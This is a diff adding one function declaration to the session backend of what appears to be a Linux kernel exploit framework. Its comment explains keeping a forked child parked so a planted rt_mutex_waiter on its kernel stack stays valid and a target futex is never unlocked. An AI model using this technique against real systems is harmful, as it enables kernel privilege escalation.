@@ -39,6 +39,17 @@ namespace ghostlock::session::backend {
                                                  const memory::WriteRequest &request,
                                                  const char *desc);
 
+        /* One route write executed in a forked child that parks after delivery
+         * (GhostSam's walk-child shape): the child arms the parked walk, runs
+         * attack_write, reports its verdict over a pipe and never exits, so the
+         * stamped rt_mutex_waiter on its kernel stack stays valid and the
+         * owner's target futex is never unlocked. Returns the child's verdict;
+         * a missing verdict leaves the child parked and returns false. */
+        template <class Middleware>
+        [[nodiscard]] static bool parked_write(ExploitSession &session,
+                                               const memory::WriteRequest &request,
+                                               const char *desc);
+
         /* Stage: process setup and profile installation (middleware-free). */
         [[nodiscard]] static StageResult run_setup(ExploitSession &session,
                                                    const profile::kernel_offsets &decoded,
